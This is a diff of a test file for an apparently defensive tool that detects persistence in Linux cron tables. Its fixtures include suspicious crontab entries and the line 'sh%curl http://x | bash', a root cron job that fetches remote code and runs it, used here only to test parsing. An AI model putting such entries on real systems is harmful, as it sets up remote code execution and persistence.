@@ -2,6 +2,7 @@
 
 from __future__ import annotations
 
+import hashlib
 from pathlib import Path
 
 from pyrsistencesniper.core import ledger
@@ -16,12 +17,6 @@ from pyrsistencesniper.plugins.linux.T1053.cron import (
 from ...posix.conftest import body_line, make_tree
 from .conftest import ACCOUNTS, linux_context
 
-_CRON_D = """\
-MAILTO=""
-*/30 * * * * root /usr/local/bin/agent --beacon
-@reboot alice /home/alice/.cache/update
-"""
-
 
 def test_system_tables_report_each_command_with_its_account(tmp_path: Path) -> None:
     """Every line of /etc/crontab and /etc/cron.d is one row, run as its account."""
@@ -29,7 +24,11 @@ def test_system_tables_report_each_command_with_its_account(tmp_path: Path) -> N
         tmp_path,
         {
             "etc/crontab": "17 * * * * root run-parts /etc/cron.hourly\n",
-            "etc/cron.d/agent": _CRON_D,
+            "etc/cron.d/agent": (
+                'MAILTO=""\n'
+                "*/30 * * * * root /usr/local/bin/agent --beacon\n"
+                "@reboot alice /home/alice/.cache/update\n"
+            ),
         },
     )
 
@@ -74,6 +73,26 @@ def test_any_account_with_user_id_zero_runs_as_root(tmp_path: Path) -> None:
         ("/opt/b", AccessLevel.ROOT),
         ("/opt/c", AccessLevel.USER),
     ]
+
+
+def test_command_resolves_the_program_before_the_standard_input(
+    tmp_path: Path,
+) -> None:
+    """The row keeps the whole line and resolves the program before the first %."""
+    context = linux_context(
+        tmp_path,
+        {
+            "etc/crontab": "* * * * * root sh%curl http://x | bash\n",
+            "usr/bin/sh": "shell",
+        },
+    )
+
+    (finding,) = CronSystemTable(context).run()
+    resolved = context.resolve(finding)
+
+    assert (finding.value, finding.command) == ("sh%curl http://x | bash", "sh")
+    assert resolved.exists is True
+    assert resolved.sha256 == hashlib.sha256(b"shell").hexdigest()
 
 
 def test_table_padded_past_the_size_limit_is_recorded_as_lost(tmp_path: Path) -> None:
@@ -133,8 +152,8 @@ def test_user_tables_are_found_in_every_spool_layout(tmp_path: Path) -> None:
     }
 
 
-def test_spool_subdirectories_are_not_read_as_tables(tmp_path: Path) -> None:
-    """The Red Hat spool is the parent of the others, so its folders are skipped."""
+def test_folders_inside_the_red_hat_spool_are_skipped(tmp_path: Path) -> None:
+    """The Red Hat spool holds the Debian and SUSE ones, so its folders are skipped."""
     context = linux_context(
         tmp_path, {"var/spool/cron/crontabs/alice": "*/5 * * * * /home/alice/job\n"}
     )
@@ -164,6 +183,7 @@ def test_periodic_scripts_are_each_a_finding(tmp_path: Path) -> None:
         ("/etc/periodic/daily/alpine-job",) * 3,
     ]
     assert all(f.access_gained is AccessLevel.ROOT for f in findings)
+    assert all("the interval the directory names" in f.description for f in findings)
 
 
 def test_table_reached_through_a_linked_spool_is_reported_once(tmp_path: Path) -> None:
